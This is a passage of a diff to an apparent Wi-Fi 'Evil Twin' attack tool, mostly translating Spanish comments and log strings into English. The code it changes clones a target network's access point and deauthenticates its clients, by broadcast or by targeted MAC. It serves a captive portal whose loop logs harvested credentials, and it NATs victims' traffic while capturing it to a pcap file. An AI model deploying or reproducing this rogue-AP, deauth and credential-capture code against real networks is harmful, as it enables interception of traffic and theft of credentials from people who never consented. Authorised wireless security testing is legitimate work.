+                    f"{ap_iface} and {monitor} share the same radio. "
+                    "Use two independent adapters for AP + monitor."
                 )
 
-        # A partir de aquí la interfaz puede quedar modificada; _cleanup debe
-        # restaurarla incluso si hostapd falla.
+        # From here on the interface may be modified; _cleanup must restore it
+        # even if hostapd fails.
         self._ap_prepared = True
 
-        # Si el escaneo previo dejó esta radio en monitor, devolverla antes de
-        # que NetworkManager y hostapd se peleen por el dispositivo.
+        # If a previous scan left this radio in monitor mode, restore it before
+        # NetworkManager and hostapd fight over the device.
         if get_interface_type(ap_iface) == "monitor":
             try:
                 self.wifi.disable_monitor_mode(ap_iface)
             except Exception as exc:
-                log(f"[!] No se pudo salir de monitor en {ap_iface}: {exc}")
+                log(f"[!] Could not exit monitor mode on {ap_iface}: {exc}")
 
         if not release_device(ap_iface):
-            log(f"[!] NetworkManager no confirmó la liberación de {ap_iface}; se intentará igualmente.")
+            log(f"[!] NetworkManager did not confirm releasing {ap_iface}; continuing anyway.")
 
         safe_run(["sudo", "ip", "link", "set", ap_iface, "down"],
                  stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=3)
@@ -830,18 +829,18 @@ class EvilTwinService:
         hostapd_conf = os.path.join(session_dir, "hostapd.conf")
         with open(hostapd_conf, "w", encoding="utf-8") as handle:
             handle.write(self.build_hostapd_config(
-                ap_iface, red_target, internet_mode=True
+                ap_iface, target_net, internet_mode=True
             ))
 
         log_path = os.path.join(session_dir, "hostapd.log")
         proc = self._start_logged("hostapd", ["sudo", "hostapd", hostapd_conf], log_path)
         ok, detail = self._wait_for_hostapd(
-            proc, ap_iface, red_target.get("essid"), log_path
+            proc, ap_iface, target_net.get("essid"), log_path
         )
         if not ok:
             self.pm.terminate_proc("hostapd", timeout=2)
             last_line = self._last_line(detail)
-            raise RuntimeError(f"hostapd no pudo activar el AP en {ap_iface}.{last_line}")
+            raise RuntimeError(f"hostapd failed to bring up the AP on {ap_iface}.{last_line}")
 
         safe_run(["sudo", "ip", "link", "set", ap_iface, "up"],
                  stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=3)
@@ -854,20 +853,20 @@ class EvilTwinService:
         )
         if result.returncode != 0:
             raise RuntimeError(
-                f"No se pudo asignar {cidr} a {ap_iface}: "
+                f"Failed to assign {cidr} to {ap_iface}: "
                 f"{(result.stderr or '').strip()}"
             )
 
-        channel = red_target.get("ch", "?")
-        log(f"[+] AP '{self.sanitize_ssid(red_target.get('essid'))}' activo en "
-            f"{ap_iface} (canal {channel}, gateway {gateway}, abierto).")
+        channel = target_net.get("ch", "?")
+        log(f"[+] AP '{self.sanitize_ssid(target_net.get('essid'))}' active on "
+            f"{ap_iface} (channel {channel}, gateway {gateway}, open).")
 
     def _start_internet_dnsmasq(self, ap_iface: str, session_dir: str,
                                 gateway: str, upstream: dict, log):
-        """Arranca dnsmasq con DHCP y DNS real reenviado al upstream."""
+        """Starts dnsmasq with DHCP and real DNS forwarded to the upstream."""
         self.pm.terminate_proc("dnsmasq", timeout=2)
         ProcessManager.pkill("dnsmasq_evil.conf", full=True)
-        ProcessManager.pkill(r"dnsmasq .*Auditoria-[^ ]*/dnsmasq\.conf", full=True)
+        ProcessManager.pkill(r"dnsmasq .*(?:Audit|Auditoria)-[^ ]*/dnsmasq\.conf", full=True)
         ProcessManager.pkill(
             r"dnsmasq .*EvilTwin-NAT-[^ ]*/dnsmasq\.conf", full=True
         )
@@ -896,18 +895,18 @@ class EvilTwinService:
             hint = ""
             if "address already in use" in detail.lower():
                 hint = (
-                    f" Otro servicio está usando el puerto DNS {DNS_PORT} "
-                    "o el puerto DHCP 67."
+                    f" Another service is using DNS port {DNS_PORT} "
+                    "or DHCP port 67."
                 )
             raise RuntimeError(
-                f"dnsmasq terminó al iniciar.{hint}{self._last_line(detail)}"
+                f"dnsmasq exited on startup.{hint}{self._last_line(detail)}"
             )
 
-        dns_text = ", ".join(dns_servers[:3]) or "DNS del sistema"
-        log(f"[+] dnsmasq activo (DHCP {gateway}, DNS real -> {dns_text}).")
+        dns_text = ", ".join(dns_servers[:3]) or "system DNS"
+        log(f"[+] dnsmasq active (DHCP {gateway}, real DNS -> {dns_text}).")
 
     def _wait_for_hostapd(self, proc, ap_iface: str, ssid, log_path: str, timeout: float = 12.0):
-        """Espera a que hostapd anuncie AP-ENABLED o a que la interfaz sea tipo AP."""
+        """Waits for hostapd to log AP-ENABLED or for the interface type to become AP."""
         expected_ssid = self.sanitize_ssid(ssid)
         deadline = time.monotonic() + timeout
         last_log = ""
@@ -925,18 +924,18 @@ class EvilTwinService:
                 if not current_ssid or current_ssid == expected_ssid:
                     return True, last_log
             elif get_interface_type(ap_iface) is None:
-                # Sin iw no se puede verificar el tipo: dar un margen a hostapd.
+                # Without iw we cannot verify the interface type: give hostapd a margin.
                 if "AP-ENABLED" in last_log:
                     return True, last_log
             time.sleep(0.5)
         return False, last_log
 
     def _start_dnsmasq(self, ap_iface: str, session_dir: str, log):
-        """Arranca dnsmasq con configuración propia y verifica que siga vivo."""
+        """Starts dnsmasq with its own configuration and verifies it stays running."""
         self.pm.terminate_proc("dnsmasq", timeout=2)
-        # Limpieza dirigida de instancias huérfanas de ejecuciones anteriores.
+        # Targeted cleanup of orphaned instances from previous runs.
         ProcessManager.pkill("dnsmasq_evil.conf", full=True)
-        ProcessManager.pkill(r"dnsmasq .*Auditoria-[^ ]*/dnsmasq\.conf", full=True)
+        ProcessManager.pkill(r"dnsmasq .*(?:Audit|Auditoria)-[^ ]*/dnsmasq\.conf", full=True)
 
         conf_path = os.path.join(session_dir, "dnsmasq.conf")
         with open(conf_path, "w") as handle:
@@ -950,17 +949,17 @@ class EvilTwinService:
             hint = ""
             if "address already in use" in detail.lower():
                 hint = (
-                    f" Otro servicio está usando el puerto DNS {DNS_PORT} "
-                    "o el puerto DHCP 67."
+                    f" Another service is using DNS port {DNS_PORT} "
+                    "or DHCP port 67."
                 )
-            raise RuntimeError(f"dnsmasq terminó al iniciar.{hint}{self._last_line(detail)}")
-        log("[+] dnsmasq activo (DHCP + DNS cautivo).")
+            raise RuntimeError(f"dnsmasq exited on startup.{hint}{self._last_line(detail)}")
+        log("[+] dnsmasq active (DHCP + captive DNS).")
 
     def _start_web(self, tmp_web: str, session_dir: str, log):
-        """Arranca el servidor HTTP de captura y verifica que escuche."""
+        """Starts the HTTP capture server and verifies it is listening."""
         capture_script = os.path.join(tmp_web, "capture.py")
         if not os.path.isfile(capture_script):
-            raise RuntimeError("No se generó el servidor de captura.")
+            raise RuntimeError("Capture server script was not generated.")
 
         log_path = os.path.join(session_dir, "web.log")
         python = sys.executable or "python3"
@@ -970,33 +969,33 @@ class EvilTwinService:
             detail = self._read_log(log_path)
             hint = ""
             if "address already in use" in detail.lower() or "errno 98" in detail.lower():
-                hint = " Otro proceso está usando el puerto 80."
-            raise RuntimeError(f"El servidor web cautivo terminó al iniciar.{hint}{self._last_line(detail)}")
-        log("[+] Servidor web cautivo activo en el puerto 80.")
+                hint = " Another process is using port 80."
+            raise RuntimeError(f"Captive web server exited on startup.{hint}{self._last_line(detail)}")
+        log("[+] Captive web server active on port 80.")
 
     # ------------------------------------------------------------------
     # Deauth
     # ------------------------------------------------------------------
 
-    def _start_single_deauth(self, mon_deauth, ap_iface, red_target, deauth_mode, cliente_mac, log):
+    def _start_single_deauth(self, mon_deauth, ap_iface, target_net, deauth_mode, client_mac, log):
         if not mon_deauth:
-            raise RuntimeError("No hay interfaz de monitor para el deauth.")
+            raise RuntimeError("No monitor interface available for deauth.")
         if mon_deauth == ap_iface or share_phy(mon_deauth, ap_iface):
-            raise RuntimeError(f"{mon_deauth} comparte radio con {ap_iface}.")
-        if deauth_mode == "directed" and cliente_mac:
-            log(f"[*] Deauth dirigido al cliente: {cliente_mac}")
+            raise RuntimeError(f"{mon_deauth} shares a radio with {ap_iface}.")
+        if deauth_mode == "directed" and client_mac:
+            log(f"[*] Directed deauth targeting client: {client_mac}")
         else:
-            log("[*] Deauth en modo broadcast (todos los clientes).")
+            log("[*] Broadcast deauth (all clients).")
         self.wifi.start_deauth_attack(
             mon_iface=mon_deauth,
-            target_red=red_target,
-            cliente_mac=cliente_mac if deauth_mode == "directed" else None,
+            target_net=target_net,
+            client_mac=client_mac if deauth_mode == "directed" else None,
             count="0",
             on_output=log,
         )
 
     # ------------------------------------------------------------------
-    # Iptables (cadenas propias, sin flush global)
+    # Iptables (dedicated chains, no global flush)
     # ------------------------------------------------------------------
 
     @staticmethod
@@ -1015,17 +1014,17 @@ class EvilTwinService:
         if not self._chain_exists(table, chain):
             result = self._iptables("-N", chain, table=table)
             if result.returncode != 0 and not self._chain_exists(table, chain):
-                raise RuntimeError(f"No se pudo crear la cadena iptables {chain}: {(result.stderr or '').strip()}")
+                raise RuntimeError(f"Failed to create iptables chain {chain}: {(result.stderr or '').strip()}")
 
     def _insert_jump(self, table: str, parent: str, iface: str, chain: str):
         check = self._iptables("-C", parent, "-i", iface, "-j", chain, table=table)
         if check.returncode != 0:
             result = self._iptables("-I", parent, "1", "-i", iface, "-j", chain, table=table)
             if result.returncode != 0:
-                raise RuntimeError(f"No se pudo enlazar {parent} -> {chain}: {(result.stderr or '').strip()}")
+                raise RuntimeError(f"Failed to link {parent} -> {chain}: {(result.stderr or '').strip()}")
 
     def _insert_rule(self, table: str, parent: str, arguments, chain: str):
-        """Inserta un salto con argumentos arbitrarios (``-s``, ``-o``...)."""
+        """Inserts a jump with arbitrary match arguments (``-s``, ``-o``...)."""
         args = tuple(arguments)
         check = self._iptables("-C", parent, *args, "-j", chain, table=table)
         if check.returncode == 0:
@@ -1035,12 +1034,12 @@ class EvilTwinService:
         )
         if result.returncode != 0:
             raise RuntimeError(
-                f"No se pudo enlazar {parent} -> {chain}: "
+                f"Failed to link {parent} -> {chain}: "
                 f"{(result.stderr or '').strip()}"
             )
 
     def _install_iptables(self, ap_iface: str):
-        """Redirige HTTP/DNS y permite DHCP en cadenas propias de DragonFly."""
+        """Redirects HTTP/DNS and allows DHCP in DragonFly's own chains."""
         self._iptables_iface = ap_iface
         self._ensure_chain("nat", NAT_CHAIN)
         self._ensure_chain("filter", INPUT_CHAIN)
@@ -1081,11 +1080,11 @@ class EvilTwinService:
     def _install_internet_iptables(self, ap_iface: str, upstream_iface: str,
                                    gateway: str, log):
         """
-        Instala NAT IPv4, DNS local y forwarding AP <-> upstream.
+        Installs IPv4 NAT, local DNS, and AP <-> upstream forwarding.
 
-        No se redirige HTTP al portal: el tráfico web debe salir a Internet.
-        Las consultas DNS de los clientes sí se redirigen al dnsmasq local para
-        que use los DNS reales del upstream.
+        HTTP is not redirected to a portal: web traffic must exit to the
+        Internet. Client DNS queries are redirected to the local dnsmasq so
+        it uses the upstream's real DNS servers.
         """
         self._iptables_iface = ap_iface
         self._upstream_iface = upstream_iface
@@ -1095,7 +1094,7 @@ class EvilTwinService:
                 ipaddress.IPv4Interface(f"{gateway}/24").network
             )
         except ValueError as exc:
-            raise RuntimeError(f"Gateway IPv4 inválido: {gateway}") from exc
+            raise RuntimeError(f"Invalid IPv4 gateway: {gateway}") from exc
 
         for table, chain in (
             ("nat", NAT_CHAIN),
@@ -1156,11 +1155,11 @@ class EvilTwinService:
             "filter", "FORWARD",
             ("-i", upstream_iface, "-o", ap_iface), FORWARD_CHAIN,
         )
-        log(f"[+] NAT activo: {self._ap_subnet} -> {upstream_iface} "
-            f"(MASQUERADE) y DNS -> {gateway}:{DNS_PORT}.")
+        log(f"[+] NAT active: {self._ap_subnet} -> {upstream_iface} "
+            f"(MASQUERADE) and DNS -> {gateway}:{DNS_PORT}.")
 
     def _delete_jumps(self, table: str, parent: str, chain: str):
-        """Borra cualquier regla de ``parent`` que salte a nuestra cadena."""
+        """Deletes any rule in ``parent`` that jumps to our chain."""
         result = self._iptables("-S", parent, table=table)
         if result.returncode != 0:
             return
@@ -1173,7 +1172,7 @@ class EvilTwinService:
             self._iptables("-D", *parts[1:], table=table)
 
     def _cleanup_iptables(self):
-        """Elimina solo las cadenas y saltos creados por DragonFly."""
+        """Removes only the chains and jump rules created by DragonFly."""
         for table, parent, chain in (
             ("nat", "PREROUTING", NAT_CHAIN),
             ("nat", "POSTROUTING", POST_CHAIN),
@@ -1186,7 +1185,7 @@ class EvilTwinService:
         self._iptables_iface = None
 
     # ------------------------------------------------------------------
-    # Sysctl, captura y bucle de Internet
+    # Sysctl, capture, and Internet loop
     # ------------------------------------------------------------------
 
     @staticmethod
@@ -1214,7 +1213,7 @@ class EvilTwinService:
         )
         if result.returncode != 0:
             message = (
-                f"No se pudo ajustar {key}={value}: "
+                f"Failed to set {key}={value}: "
                 f"{(result.stderr or '').strip()}"
             )
             if required:
@@ -1222,21 +1221,21 @@ class EvilTwinService:
             log(f"[!] {message}")
 
     def _set_internet_sysctls(self, ap_iface: str, upstream_iface: str, log):
-        """Activa forwarding y relaja rp_filter para el tráfico NAT."""
+        """Enables IPv4 forwarding and relaxes rp_filter for NAT traffic."""
         self._set_sysctl("net.ipv4.ip_forward", "1", log, required=True)
         for iface in (ap_iface, upstream_iface):
             self._set_sysctl(
                 f"net.ipv4.conf.{iface}.rp_filter", "2", log
             )
         self._set_sysctl("net.ipv4.conf.all.rp_filter", "2", log)
-        # Evita que los clientes intenten salir por IPv6 sin pasar por el Pi.
+        # Prevent clients from trying to bypass the Pi over IPv6.
         self._set_sysctl(
             f"net.ipv6.conf.{ap_iface}.disable_ipv6", "1", log
         )
-        log("[+] IPv4 forwarding activo y rp_filter en modo loose.")
+        log("[+] IPv4 forwarding active and rp_filter set to loose mode.")
 
     def _restore_sysctls(self, log):
-        """Devuelve los valores originales de los sysctl modificados."""
+        """Restores original values of modified sysctl settings."""
         if not self._sysctl_state:
             return
         for key, value in reversed(list(self._sysctl_state.items())):
@@ -1247,7 +1246,7 @@ class EvilTwinService:
                 timeout=5,
             )
             if result.returncode != 0:
-                log(f"[!] No se pudo restaurar {key}={value}.")
+                log(f"[!] Failed to restore {key}={value}.")
         self._sysctl_state = {}
 
     @staticmethod
@@ -1261,10 +1260,10 @@ class EvilTwinService:
         return None
 
     def _start_capture(self, ap_iface: str, session_dir: str, log):
-        """Captura el tráfico del AP en un pcap si tcpdump está instalado."""
+        """Captures AP traffic into a pcap file if tcpdump is installed."""
         binary = self._find_tcpdump()
         if not binary:
-            log("[!] tcpdump no está instalado; la captura pcap queda deshabilitada.")
+            log("[!] tcpdump is not installed; pcap capture is disabled.")
             return
         pcap_path = os.path.join(session_dir, "traffic.pcap")
         log_path = os.path.join(session_dir, "capture.log")
@@ -1276,14 +1275,14 @@ class EvilTwinService:
         )
         time.sleep(0.8)
         if proc.poll() is not None:
-            log(f"[!] tcpdump terminó al iniciar: {self._last_line(self._read_log(log_path))}")
+            log(f"[!] tcpdump exited on startup: {self._last_line(self._read_log(log_path))}")
             return
         self._capture_started = True
-        log(f"[+] Captura de tráfico activa: {pcap_path}")
+        log(f"[+] Traffic capture active: {pcap_path}")
 
     def _internet_loop(self, session_dir: str, ap_iface: str,
                        upstream_iface: str, log, on_client=None):
-        """Vigila procesos, upstream y leases DHCP de los clientes."""
+        """Monitors processes, upstream route, and client DHCP leases."""
         lease_file = os.path.join(session_dir, "dnsmasq.leases")
         seen_clients = set()
         warned = set()
@@ -1291,7 +1290,7 @@ class EvilTwinService:
         while not self._stop_event.is_set():
             time.sleep(2)
             if not self.pm.is_running("hostapd"):
-                log("[!] hostapd se detuvo inesperadamente; cerrando Evil Twin.")
+                log("[!] hostapd stopped unexpectedly; shutting down Evil Twin.")
                 break
 
             for name in ("dnsmasq", "capture"):
@@ -1299,7 +1298,7 @@ class EvilTwinService:
                     continue
                 if name not in warned and not self.pm.is_running(name):
                     warned.add(name)
-                    log(f"[!] {name} se detuvo; el modo con Internet puede estar incompleto.")
+                    log(f"[!] {name} stopped; Internet mode may be degraded.")
 
             if time.monotonic() >= next_upstream_check:
                 next_upstream_check = time.monotonic() + 10
@@ -1307,12 +1306,12 @@ class EvilTwinService:
                 if not route:
                     if "upstream" not in warned:
                         warned.add("upstream")
-                        log("[!] No hay ruta por defecto; los clientes no tendrán Internet.")
+                        log("[!] No default route; clients will not have Internet access.")
                 elif route.get("iface") != upstream_iface:
                     if "upstream_change" not in warned:
                         warned.add("upstream_change")
-                        log(f"[!] El upstream cambió a {route.get('iface')}; "
-                            f"el NAT sigue apuntando a {upstream_iface}.")
+                        log(f"[!] Upstream changed to {route.get('iface')}; "
+                            f"NAT still targets {upstream_iface}.")
 
             if not os.path.exists(lease_file):
                 continue
@@ -1329,17 +1328,17 @@ class EvilTwinService:
                 if ip in seen_clients:
                     continue
                 seen_clients.add(ip)
-                display = hostname if hostname and hostname != "*" else "sin hostname"
-                log(f"[+] Cliente: {ip} ({display}, {mac})")
+                display = hostname if hostname and hostname != "*" else "no hostname"
+                log(f"[+] Client: {ip} ({display}, {mac})")
                 if on_client:
                     try:
                         on_client(ip, mac, hostname)
                     except Exception:
                         pass
-        log("[*] Bucle de Internet finalizado.")
+        log("[*] Internet loop finished.")
 
     # ------------------------------------------------------------------
-    # Bucle de credenciales y limpieza
+    # Credential loop and cleanup
     # ------------------------------------------------------------------
 
     def _credential_loop(self, cred_log: str, log, on_cred):
@@ -1348,12 +1347,12 @@ class EvilTwinService:
         while not self._stop_event.is_set():
             time.sleep(2)
             if not self.pm.is_running("hostapd"):
-                log("[!] hostapd se detuvo inesperadamente; cerrando Evil Twin.")
+                log("[!] hostapd stopped unexpectedly; shutting down Evil Twin.")
                 break
             for name in ("dnsmasq", "web_server"):
                 if name not in warned and not self.pm.is_running(name):
                     warned.add(name)
-                    log(f"[!] {name} se detuvo; el portal puede estar incompleto.")
+                    log(f"[!] {name} stopped; the portal may be incomplete.")
 
             if not os.path.exists(cred_log):
                 continue
@@ -1367,13 +1366,13 @@ class EvilTwinService:
                     cleaned = line.strip()
                     if not cleaned:
                         continue
-                    log(f"[+] Credencial: {cleaned}")
+                    log(f"[+] Credential: {cleaned}")
                     if on_cred:
                         on_cred(cleaned)
                 last_lines = len(lines)
 
     def _cleanup(self, session_dir, ap_iface: str, monitor_ifaces, log):
-        """Detiene todo, restaura interfaces y elimina las reglas propias."""
+        """Stops everything, restores interfaces, and removes our rules."""
         self._stop_event.set()
 
         try:
@@ -1404,7 +1403,7 @@ class EvilTwinService:
             try:
                 self.wifi.disable_monitor_mode(monitor)
             except Exception as exc:
-                log(f"[!] No se pudo restaurar {monitor}: {exc}")
+                log(f"[!] Could not restore {monitor}: {exc}")
 
         if self._ap_prepared:
             self._restore_ap_interface(ap_iface, log)
@@ -1415,7 +1414,7 @@ class EvilTwinService:
             self._tmp_web = None
 
     def _restore_ap_interface(self, ap_iface: str, log):
-        """Devuelve la interfaz AP a modo managed y a NetworkManager."""
+        """Returns the AP interface to managed mode and NetworkManager."""
         if not ap_iface:
             return
         safe_run(["sudo", "ip", "link", "set", ap_iface, "down"], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=3)
@@ -1423,16 +1422,16 @@ class EvilTwinService:
         safe_run(["sudo", "ip", "addr", "flush", "dev", ap_iface], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=3)
         safe_run(["sudo", "ip", "link", "set", ap_iface, "up"], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=3)
         if restore_device(ap_iface):
-            log(f"[+] {ap_iface} devuelta a NetworkManager.")
+            log(f"[+] {ap_iface} returned to NetworkManager.")
         else:
-            log(f"[!] No se pudo devolver {ap_iface} a NetworkManager.")
+            log(f"[!] Could not return {ap_iface} to NetworkManager.")
 
     # ------------------------------------------------------------------
-    # Utilidades de procesos y logs
+    # Process and log utilities
     # ------------------------------------------------------------------
 
     def _start_logged(self, name: str, cmd, log_path: str):
-        """Lanza un proceso redirigiendo stdout/stderr a un log de la sesión."""
+        """Launches a process redirecting stdout/stderr to a session log."""
         handle = open(log_path, "ab", buffering=0)
         try:
             proc = safe_popen(cmd, stdout=handle, stderr=subprocess.STDOUT)
@@ -1464,23 +1463,23 @@ class EvilTwinService:
         for line in reversed((text or "").splitlines()):
             cleaned = line.strip()
             if cleaned:
-                return f" Detalle: {cleaned}"
+                return f" Detail: {cleaned}"
         return ""
 
-    def _limpiar_procesos_previos(self):
-        """Mata solo procesos huérfanos propios de ataques anteriores."""
+    def _cleanup_previous_processes(self):
+        """Kills only orphaned processes belonging to previous attacks."""
         for name in ("deauth_active", "deauth", "web_server", "dnsmasq", "hostapd"):
             try:
                 self.pm.terminate_proc(name, timeout=2)
             except Exception:
                 pass
 
-        # Patrones dirigidos: no se toca un hostapd/dnsmasq ajeno al ataque.
+        # Targeted patterns: never touch an unrelated hostapd/dnsmasq.
         ProcessManager.pkill("hostapd_evil.conf", full=True)
-        ProcessManager.pkill(r"hostapd .*Auditoria-[^ ]*/hostapd\.conf", full=True)
+        ProcessManager.pkill(r"hostapd .*(?:Audit|Auditoria)-[^ ]*/hostapd\.conf", full=True)
         ProcessManager.pkill(r"hostapd .*EvilTwin-NAT-[^ ]*/hostapd\.conf", full=True)
         ProcessManager.pkill("dnsmasq_evil.conf", full=True)
-        ProcessManager.pkill(r"dnsmasq .*Auditoria-[^ ]*/dnsmasq\.conf", full=True)
+        ProcessManager.pkill(r"dnsmasq .*(?:Audit|Auditoria)-[^ ]*/dnsmasq\.conf", full=True)
         ProcessManager.pkill(r"dnsmasq .*EvilTwin-NAT-[^ ]*/dnsmasq\.conf", full=True)
         ProcessManager.pkill("capture.py", full=True)
         ProcessManager.pkill(r"tcpdump .*EvilTwin-NAT-[^ ]*/traffic\.pcap", full=True)
